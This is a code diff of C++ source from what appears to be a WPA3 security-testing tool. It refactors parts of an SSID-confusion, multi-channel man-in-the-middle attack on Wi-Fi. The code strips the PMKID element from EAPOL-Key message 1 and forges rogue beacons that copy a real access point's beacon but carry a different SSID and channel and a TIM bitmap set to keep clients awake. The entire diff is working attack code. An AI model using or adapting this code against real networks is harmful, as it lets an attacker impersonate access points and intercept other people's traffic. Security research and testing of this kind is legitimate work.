@@ -1,81 +1,96 @@
 #include "attacks/mc_mitm/client_state.h"
 #include "attacks/mc_mitm/mc_mitm.h"
 #include "attacks/mc_mitm/ssid_confusion/ssid_helper.h"
+#include "net_parser/byte_order.h"
+#include "net_parser/dot11/ie.h"
+#include "net_parser/dot11/mgmt.h"
 #include "net_parser/eap_defs.h"
 #include "net_parser/kde_defs.h"
+#include <cstring>
 
 namespace wpa3_tester::ssid_confusion {
 using namespace std;
-//TODO test
-// Strip PMKID KDE from EAPOL-Key msg1 key data (IEEE 802.11-2024, Sec.12.7.2, Fig 12-40).
-// Msg1 Key MIC Present=0 -> key data is unprotected plaintext.
+
 bool strip_pmkid_kde(frame_raw_t &raw) {
 	using namespace eap;
 	using namespace kde;
-	static constexpr uint8_t snap_eapol[] = { ETHERTYPE_EAPOL_HI, ETHERTYPE_EAPOL_LO };
-	const auto snap = ranges::search(raw, snap_eapol).begin();
+	const auto snap_hdr = llc_snap::to_bytes(llc_snap::HDR_EAPOL);
+	const auto snap = ranges::search(raw, snap_hdr).begin();
 	if(snap == raw.end()) return false;
-	const size_t eapol_off = static_cast<size_t>(snap - raw.begin()) + 2;
-	if(eapol_off + EAPOL_KEY_OFF_KD > raw.size()) return false;
+	const size_t eapol_off = static_cast<size_t>(snap - raw.begin()) + snap_hdr.size();
+	if(raw.size() < eapol_off + sizeof(EapolKeyFixed)) return false;
+	if(raw[eapol_off + EAPOL_TYPE_OFF] != EAPOL_KEY) return false;
 	const size_t kdlen_off = eapol_off + EAPOL_KEY_OFF_KD_LEN;
-	uint16_t kdlen = static_cast<uint16_t>(raw[kdlen_off]) << 8 | raw[kdlen_off + 1];
-	if(kdlen < PMKID_KDE_SIZE || eapol_off + EAPOL_KEY_OFF_KD + kdlen > raw.size()) return false;
-	static constexpr uint8_t pmkid_kde_hdr[] = {
-		KDE_TYPE, PMKID_KDE_LEN, IEEE_OUI[0], IEEE_OUI[1], IEEE_OUI[2], KDE_PMKID
-	};
+	const uint16_t kdlen = byte_order::load_be<uint16_t>(raw, kdlen_off);
+	if(kdlen < PMKID_KDE_SIZE || raw.size() < eapol_off + EAPOL_KEY_OFF_KD + kdlen) return false;
+	const size_t pktlen_off = eapol_off + EAPOL_LEN_OFF;
+	const uint16_t pktlen = byte_order::load_be<uint16_t>(raw, pktlen_off);
+	if(pktlen < PMKID_KDE_SIZE) return false;
+	const auto pmkid_kde = make_pmkid_kde();
 	const auto kd_begin = raw.begin() + static_cast<ptrdiff_t>(eapol_off + EAPOL_KEY_OFF_KD);
 	const auto kd_end   = kd_begin + kdlen;
-	const auto kde_it   = std::search(kd_begin, kd_end, std::begin(pmkid_kde_hdr), std::end(pmkid_kde_hdr));
+	const auto kde_it   = std::search(kd_begin, kd_end, pmkid_kde.begin(), pmkid_kde.begin() + KDE_HDR_SIZE);
 	if(kde_it == kd_end) return false;
 	raw.erase(kde_it, kde_it + PMKID_KDE_SIZE);
-	kdlen -= static_cast<uint16_t>(PMKID_KDE_SIZE);
-	raw[kdlen_off]     = static_cast<uint8_t>(kdlen >> 8);
-	raw[kdlen_off + 1] = static_cast<uint8_t>(kdlen);
-	const size_t pktlen_off = eapol_off + EAPOL_LEN_OFF;
-	uint16_t pktlen = (static_cast<uint16_t>(raw[pktlen_off]) << 8) | raw[pktlen_off + 1];
-	pktlen -= static_cast<uint16_t>(PMKID_KDE_SIZE);
-	raw[pktlen_off]     = static_cast<uint8_t>(pktlen >> 8);
-	raw[pktlen_off + 1] = static_cast<uint8_t>(pktlen);
+	byte_order::store_be<uint16_t>(raw, kdlen_off, static_cast<uint16_t>(kdlen - PMKID_KDE_SIZE));
+	byte_order::store_be<uint16_t>(raw, pktlen_off, static_cast<uint16_t>(pktlen - PMKID_KDE_SIZE));
 	return true;
 }
-unique_ptr<Dot11Beacon> SsidConfusion::make_confused_beacon(const Dot11Beacon &real,
+
+frame_raw_t SsidConfusion::make_confused_beacon(const frame_raw_t &real,
 	const MacAddr &rogue_mac, const Channel &rogue_ch,
 	const optional<string> &confused_ssid) {
-	auto b = Dot11Beacon(real.addr1(), tins_mac(rogue_mac));
-	b.addr3(tins_mac(rogue_mac));
-	b.timestamp(real.timestamp());
-	b.interval(real.interval());
-	b.capabilities() = real.capabilities();
+	if(real.size() < sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed)) return {};
+	const auto *real_hdr = reinterpret_cast<const dot11::MgmtHdr *>(real.data());
+	const size_t fixed_off = sizeof(dot11::MgmtHdr);
+	const size_t ie_start = fixed_off + sizeof(dot11::BeaconFixed);
+	const uint8_t *ies = real.data() + ie_start;
+	const size_t ies_len = real.size() - ie_start;
+
+	dot11::MgmtHdr hdr{};
+	hdr.fc = {dot11::make_fc0(dot11::TYPE_MGMT, dot11::MGMT_BEACON), 0};
+	hdr.addr1 = real_hdr->addr1;
+	hdr.addr2 = rogue_mac;
+	hdr.addr3 = rogue_mac;
+
+	frame_raw_t out;
+	out.reserve(real.size());
+	out.resize(sizeof(hdr) + sizeof(dot11::BeaconFixed));
+	memcpy(out.data(), &hdr, sizeof(hdr));
+	memcpy(out.data() + fixed_off, real.data() + fixed_off, sizeof(dot11::BeaconFixed));
+
 	const bool is_24ghz = (rogue_ch.band == WifiBand::BAND_2_4);
-	// need to be reallocated because len can be changed
-	for(const auto &opt: real.options()) {
-		if(opt.option() == Dot11::SSID && confused_ssid) {
-			b.add_option({ Dot11::SSID,
-				static_cast<uint8_t>(confused_ssid->size()),
-				reinterpret_cast<const uint8_t *>(confused_ssid->data()) });
-		// VHT IEs are invalid on 2.4 GHz - drop them
-		} else if(is_24ghz && (opt.option() == Dot11ManagementFrame::VHT_OP ||
-		                       opt.option() == Dot11ManagementFrame::VHT_CAP)) {
+	for(size_t i = 0; i + dot11::IE_HDR_SIZE <= ies_len;) {
+		const uint8_t tag = ies[i];
+		const uint8_t len = ies[i + 1];
+		if(i + dot11::IE_HDR_SIZE + len > ies_len) break;
+		const size_t pos = out.size();
+		if(tag == static_cast<uint8_t>(dot11::IE_SSID) && confused_ssid) {
+			const size_t new_len = min(confused_ssid->size(), dot11::SSID_MAX_LEN);
+			out.push_back(tag);
+			out.push_back(static_cast<uint8_t>(new_len));
+			out.insert(out.end(),
+				reinterpret_cast<const uint8_t *>(confused_ssid->data()),
+				reinterpret_cast<const uint8_t *>(confused_ssid->data()) + new_len);
+		} else if(is_24ghz && (tag == static_cast<uint8_t>(dot11::IE_VHT_OPERATION) ||
+		                       tag == static_cast<uint8_t>(dot11::IE_VHT_CAPS))) {
+			// VHT IEs are invalid on 2.4 GHz
 		} else {
-			b.add_option(opt);
+			out.insert(out.end(), ies + i, ies + i + dot11::IE_HDR_SIZE + len);
+			if(tag == static_cast<uint8_t>(dot11::IE_DS_PARAM_SET) && len >= 1) {
+				out[pos + dot11::IE_HDR_SIZE] = rogue_ch.ch_num;
+			} else if(tag == static_cast<uint8_t>(dot11::IE_HT_OPERATION) && len >= 1) {
+				out[pos + dot11::IE_HDR_SIZE] = rogue_ch.ch_num;
+			} else if(tag == static_cast<uint8_t>(dot11::IE_TIM) && len >= 4) {
+				// TIM bitmap 0xFF: signals pending traffic for all STAs -> keeping clients awake (on PS-Poll)
+				//FIXME its only fallback? - not correct solution, but client will be awake for longer time
+				fill(out.begin() + static_cast<ptrdiff_t>(pos + dot11::IE_HDR_SIZE + 3),
+					out.begin() + static_cast<ptrdiff_t>(pos + dot11::IE_HDR_SIZE + len),
+					uint8_t{0xFF});
+			}
 		}
+		i += dot11::IE_HDR_SIZE + len;
 	}
-	// ------ in place changes
-	if(auto *ch_ie = b.search_option(Dot11ManagementFrame::DS_SET))
-		const_cast<uint8_t *>(ch_ie->data_ptr())[0] = rogue_ch.ch_num;
-	if(auto *ht_ie = b.search_option(Dot11ManagementFrame::HT_OPERATION)) {
-		if(ht_ie->data_size() >= 1)
-			const_cast<uint8_t *>(ht_ie->data_ptr())[0] = rogue_ch.ch_num;
-	}
-	//FIXME VHT_OPERATION on 5 GHz: center freq segments depend on channel width - needs lookup table
-	// TIM bitmap 0xFF: signals pending traffic for all STAs -> keeping clients awake (on PS-Poll)
-	//FIXME its only fallback? - not correct solution, but client will be awake for longer time
-	if(auto *tim_ie = b.search_option(Dot11ManagementFrame::TIM)) {
-		if(tim_ie->data_size() >= 4) {
-			auto *data = const_cast<uint8_t *>(tim_ie->data_ptr());
-			fill(data + 3, data + tim_ie->data_size(), uint8_t{0xFF});
-		}
-	}
-	return make_unique<Dot11Beacon>(std::move(b));
+	return out;
 }
 }
